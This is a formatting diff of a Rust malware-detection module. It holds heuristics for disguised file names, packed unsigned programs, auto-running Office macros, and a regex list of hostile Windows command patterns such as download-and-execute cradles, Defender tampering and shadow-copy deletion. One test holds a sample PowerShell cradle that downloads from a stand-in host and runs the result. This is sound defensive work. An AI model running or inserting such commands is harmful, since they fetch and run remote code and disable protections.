@@ -21,7 +21,11 @@ pub struct Hit {
 }
 
 fn hit(check: &'static str, detail: impl Into<String>) -> Hit {
-    Hit { severity: Severity::Suspicious, check, detail: detail.into() }
+    Hit {
+        severity: Severity::Suspicious,
+        check,
+        detail: detail.into(),
+    }
 }
 
 /// Why a file is being looked at. Some checks only make sense when the file
@@ -34,18 +38,23 @@ pub enum Origin {
 }
 
 const EXECUTABLE_EXTS: &[&str] = &[
-    "exe", "scr", "com", "pif", "cpl", "msi", "bat", "cmd", "js", "jse", "vbs", "vbe", "wsf", "hta", "ps1", "lnk", "dll",
+    "exe", "scr", "com", "pif", "cpl", "msi", "bat", "cmd", "js", "jse", "vbs", "vbe", "wsf", "hta", "ps1", "lnk",
+    "dll",
 ];
 const DECOY_EXTS: &[&str] = &[
     "pdf", "doc", "docx", "xls", "xlsx", "ppt", "pptx", "txt", "rtf", "jpg", "jpeg", "png", "gif", "mp3", "mp4", "avi",
     "zip", "rar", "csv", "html",
 ];
 const SCRIPT_EXTS: &[&str] = &["ps1", "psm1", "vbs", "vbe", "js", "jse", "wsf", "hta", "bat", "cmd"];
-const OFFICE_ZIP_EXTS: &[&str] = &["docm", "xlsm", "pptm", "dotm", "xltm", "xlam", "ppam", "docx", "xlsx", "pptx"];
+const OFFICE_ZIP_EXTS: &[&str] = &[
+    "docm", "xlsm", "pptm", "dotm", "xltm", "xlam", "ppam", "docx", "xlsx", "pptx",
+];
 const OFFICE_OLE_EXTS: &[&str] = &["doc", "xls", "ppt", "dot", "xlt"];
 
 fn ext_of(path: &Path) -> String {
-    path.extension().map(|e| e.to_string_lossy().to_ascii_lowercase()).unwrap_or_default()
+    path.extension()
+        .map(|e| e.to_string_lossy().to_ascii_lowercase())
+        .unwrap_or_default()
 }
 
 /// Files worth deep-scanning: executables, scripts, Office documents and
@@ -57,7 +66,10 @@ pub fn is_interesting(path: &Path, head: &[u8]) -> bool {
         || SCRIPT_EXTS.contains(&ext.as_str())
         || OFFICE_ZIP_EXTS.contains(&ext.as_str())
         || OFFICE_OLE_EXTS.contains(&ext.as_str())
-        || matches!(ext.as_str(), "sys" | "jar" | "iso" | "img" | "one" | "chm" | "reg" | "xll" | "wll")
+        || matches!(
+            ext.as_str(),
+            "sys" | "jar" | "iso" | "img" | "one" | "chm" | "reg" | "xll" | "wll"
+        )
 }
 
 /// Run all heuristics on a file whose contents are in `data`.
@@ -74,7 +86,10 @@ pub fn analyze(path: &Path, data: &[u8], sig: &SignatureStatus, origin: Origin) 
     }
 
     if SCRIPT_EXTS.contains(&ext.as_str()) {
-        if let Ok(text) = std::str::from_utf8(data).map(str::to_owned).or_else(|_| decode_utf16(data).ok_or(())) {
+        if let Ok(text) = std::str::from_utf8(data)
+            .map(str::to_owned)
+            .or_else(|_| decode_utf16(data).ok_or(()))
+        {
             hits.extend(analyze_command(&text).into_iter().map(|mut h| {
                 h.check = "script";
                 h
@@ -97,7 +112,10 @@ pub fn analyze(path: &Path, data: &[u8], sig: &SignatureStatus, origin: Origin) 
 pub fn check_file_name(path: &Path) -> Option<Hit> {
     let name = path.file_name()?.to_string_lossy().to_string();
     if name.contains('\u{202E}') {
-        return Some(hit("rtlo-filename", "File name uses a hidden character to disguise its real extension"));
+        return Some(hit(
+            "rtlo-filename",
+            "File name uses a hidden character to disguise its real extension",
+        ));
     }
     let lower = name.to_ascii_lowercase();
     let parts: Vec<&str> = lower.split('.').collect();
@@ -162,15 +180,23 @@ fn check_pe(path: &Path, data: &[u8], sig: &SignatureStatus, origin: Origin) -> 
     let signed = sig.is_signed();
 
     if *sig == SignatureStatus::Invalid {
-        hits.push(hit("invalid-signature", "Program has a broken or untrusted digital signature (it may have been tampered with)"));
+        hits.push(hit(
+            "invalid-signature",
+            "Program has a broken or untrusted digital signature (it may have been tampered with)",
+        ));
     }
 
     if !signed {
         // Known packer section names.
         for section in &pe.sections {
-            let name = String::from_utf8_lossy(&section.name).trim_end_matches('\0').to_ascii_lowercase();
+            let name = String::from_utf8_lossy(&section.name)
+                .trim_end_matches('\0')
+                .to_ascii_lowercase();
             if let Some((_, packer)) = PACKER_SECTIONS.iter().find(|(s, _)| *s == name) {
-                hits.push(hit("packed", format!("Unsigned program packed with {packer}, often used to hide malware")));
+                hits.push(hit(
+                    "packed",
+                    format!("Unsigned program packed with {packer}, often used to hide malware"),
+                ));
                 break;
             }
         }
@@ -199,7 +225,11 @@ fn check_pe(path: &Path, data: &[u8], sig: &SignatureStatus, origin: Origin) -> 
         // Unsigned code that actually runs from a folder programs rarely live in.
         let lower = path.to_string_lossy().to_ascii_lowercase();
         if origin != Origin::File && paths::is_risky_location(path) && !lower.contains("\\downloads\\") {
-            let how = if origin == Origin::Startup { "starts with Windows" } else { "is running" };
+            let how = if origin == Origin::Startup {
+                "starts with Windows"
+            } else {
+                "is running"
+            };
             hits.push(hit(
                 "unsigned-risky-location",
                 format!("Unsigned program {how} from a temporary or app-data folder"),
@@ -211,21 +241,66 @@ fn check_pe(path: &Path, data: &[u8], sig: &SignatureStatus, origin: Origin) -> 
 
 static COMMAND_PATTERNS: LazyLock<(RegexSet, Vec<&'static str>)> = LazyLock::new(|| {
     let rules: Vec<(&str, &str)> = vec![
-        (r"(?i)powershell(\.exe)?\b.*\s-(e|ec|enc|encodedcommand)\s+[A-Za-z0-9+/=]{40,}", "Runs a hidden, encoded PowerShell command"),
-        (r"(?i)(downloadstring|downloadfile|invoke-webrequest|\biwr\b|net\.webclient|start-bitstransfer).*(iex|invoke-expression|start-process|\.invoke\()", "Downloads code from the internet and runs it"),
-        (r"(?i)frombase64string.*(iex|invoke-expression|\[reflection\.assembly\]::load)", "Decodes hidden code and runs it"),
-        (r"(?i)(-w|-windowstyle)\s+(hidden|1)\b.*(http|downloadstring|-enc)", "Runs PowerShell in a hidden window to fetch code"),
-        (r"(?i)add-mppreference\s+.*-exclusion(path|process|extension)", "Adds an exclusion to Windows Defender"),
-        (r"(?i)set-mppreference\s+.*-disable(realtimemonitoring|behaviormonitoring|ioavprotection)", "Turns off Windows Defender protection"),
-        (r"(?i)vssadmin(\.exe)?\s+delete\s+shadows", "Deletes backup snapshots (common in ransomware)"),
-        (r"(?i)wmic(\.exe)?\s+shadowcopy\s+delete", "Deletes backup snapshots (common in ransomware)"),
-        (r"(?i)bcdedit(\.exe)?\s+.*recoveryenabled\s+no", "Disables Windows recovery (common in ransomware)"),
-        (r"(?i)certutil(\.exe)?\s+.*-urlcache.*https?://", "Uses certutil to download a file"),
-        (r"(?i)bitsadmin(\.exe)?\s+.*/transfer.*https?://", "Uses bitsadmin to download a file"),
-        (r"(?i)mshta(\.exe)?\s+.*(https?://|javascript:|vbscript:)", "Uses mshta to run remote or inline script"),
-        (r"(?i)regsvr32(\.exe)?\s+.*/i:\s*https?://", "Uses regsvr32 to run a remote script"),
-        (r"(?i)rundll32(\.exe)?\s+.*(javascript:|\\appdata\\|\\temp\\|\\users\\public\\)", "Uses rundll32 to run code from an unusual place"),
-        (r#"(?i)createobject\(\s*["']wscript\.shell["']\s*\).*\.run"#, "Script launches other programs"),
+        (
+            r"(?i)powershell(\.exe)?\b.*\s-(e|ec|enc|encodedcommand)\s+[A-Za-z0-9+/=]{40,}",
+            "Runs a hidden, encoded PowerShell command",
+        ),
+        (
+            r"(?i)(downloadstring|downloadfile|invoke-webrequest|\biwr\b|net\.webclient|start-bitstransfer).*(iex|invoke-expression|start-process|\.invoke\()",
+            "Downloads code from the internet and runs it",
+        ),
+        (
+            r"(?i)frombase64string.*(iex|invoke-expression|\[reflection\.assembly\]::load)",
+            "Decodes hidden code and runs it",
+        ),
+        (
+            r"(?i)(-w|-windowstyle)\s+(hidden|1)\b.*(http|downloadstring|-enc)",
+            "Runs PowerShell in a hidden window to fetch code",
+        ),
+        (
+            r"(?i)add-mppreference\s+.*-exclusion(path|process|extension)",
+            "Adds an exclusion to Windows Defender",
+        ),
+        (
+            r"(?i)set-mppreference\s+.*-disable(realtimemonitoring|behaviormonitoring|ioavprotection)",
+            "Turns off Windows Defender protection",
+        ),
+        (
+            r"(?i)vssadmin(\.exe)?\s+delete\s+shadows",
+            "Deletes backup snapshots (common in ransomware)",
+        ),
+        (
+            r"(?i)wmic(\.exe)?\s+shadowcopy\s+delete",
+            "Deletes backup snapshots (common in ransomware)",
+        ),
+        (
+            r"(?i)bcdedit(\.exe)?\s+.*recoveryenabled\s+no",
+            "Disables Windows recovery (common in ransomware)",
+        ),
+        (
+            r"(?i)certutil(\.exe)?\s+.*-urlcache.*https?://",
+            "Uses certutil to download a file",
+        ),
+        (
+            r"(?i)bitsadmin(\.exe)?\s+.*/transfer.*https?://",
+            "Uses bitsadmin to download a file",
+        ),
+        (
+            r"(?i)mshta(\.exe)?\s+.*(https?://|javascript:|vbscript:)",
+            "Uses mshta to run remote or inline script",
+        ),
+        (
+            r"(?i)regsvr32(\.exe)?\s+.*/i:\s*https?://",
+            "Uses regsvr32 to run a remote script",
+        ),
+        (
+            r"(?i)rundll32(\.exe)?\s+.*(javascript:|\\appdata\\|\\temp\\|\\users\\public\\)",
+            "Uses rundll32 to run code from an unusual place",
+        ),
+        (
+            r#"(?i)createobject\(\s*["']wscript\.shell["']\s*\).*\.run"#,
+            "Script launches other programs",
+        ),
         (r"(?i)urldownloadtofile", "Downloads a file from the internet"),
     ];
     let set = RegexSet::new(rules.iter().map(|(p, _)| *p)).expect("valid regexes");
@@ -236,7 +311,11 @@ static COMMAND_PATTERNS: LazyLock<(RegexSet, Vec<&'static str>)> = LazyLock::new
 pub fn analyze_command(text: &str) -> Vec<Hit> {
     // Collapse line breaks so multi-line scripts match patterns spanning lines
     // (capped to keep regex work bounded on huge files).
-    let flat: String = text.chars().take(2_000_000).map(|c| if c == '\n' || c == '\r' { ' ' } else { c }).collect();
+    let flat: String = text
+        .chars()
+        .take(2_000_000)
+        .map(|c| if c == '\n' || c == '\r' { ' ' } else { c })
+        .collect();
     let (set, descriptions) = &*COMMAND_PATTERNS;
     set.matches(&flat)
         .into_iter()
@@ -253,7 +332,10 @@ fn decode_utf16(data: &[u8]) -> Option<String> {
 /// Pull `vbaProject.bin` out of a modern (zip-based) Office document.
 fn extract_ooxml_vba(data: &[u8]) -> Option<Vec<u8>> {
     let mut zip = zip::ZipArchive::new(Cursor::new(data)).ok()?;
-    let name = zip.file_names().find(|n| n.to_ascii_lowercase().ends_with("vbaproject.bin"))?.to_string();
+    let name = zip
+        .file_names()
+        .find(|n| n.to_ascii_lowercase().ends_with("vbaproject.bin"))?
+        .to_string();
     let mut file = zip.by_name(&name).ok()?;
     if file.size() > 50 * 1024 * 1024 {
         return None;
@@ -264,8 +346,16 @@ fn extract_ooxml_vba(data: &[u8]) -> Option<Vec<u8>> {
 }
 
 const AUTO_EXEC: &[&str] = &[
-    "autoopen", "auto_open", "document_open", "workbook_open", "autoexec", "autoclose", "document_close",
-    "auto_close", "workbook_activate", "document_contentcontrolonenter",
+    "autoopen",
+    "auto_open",
+    "document_open",
+    "workbook_open",
+    "autoexec",
+    "autoclose",
+    "document_close",
+    "auto_close",
+    "workbook_activate",
+    "document_contentcontrolonenter",
 ];
 const MACRO_DANGER: &[(&str, &str)] = &[
     ("shell", "runs programs"),
@@ -297,9 +387,15 @@ fn check_macros(ole: &[u8]) -> Vec<Hit> {
     match (auto, dangers.is_empty()) {
         (Some(a), false) => vec![hit(
             "office-macro",
-            format!("Office macro runs automatically when opened ({a}) and {}", dangers.join(", ")),
+            format!(
+                "Office macro runs automatically when opened ({a}) and {}",
+                dangers.join(", ")
+            ),
         )],
-        (Some(a), true) => vec![hit("office-macro", format!("Office macro runs automatically when opened ({a})"))],
+        (Some(a), true) => vec![hit(
+            "office-macro",
+            format!("Office macro runs automatically when opened ({a})"),
+        )],
         _ => Vec::new(),
     }
 }
@@ -416,9 +512,8 @@ mod tests {
 
     #[test]
     fn detects_download_cradle() {
-        let hits = analyze_command(
-            "$c = New-Object Net.WebClient\n$s = $c.DownloadString('http://x.example/a.ps1')\nIEX $s",
-        );
+        let hits =
+            analyze_command("$c = New-Object Net.WebClient\n$s = $c.DownloadString('http://x.example/a.ps1')\nIEX $s");
         assert!(hits.iter().any(|h| h.detail.contains("Downloads code")));
         assert!(analyze_command("Get-ChildItem C:\\ | Sort-Object Length").is_empty());
     }
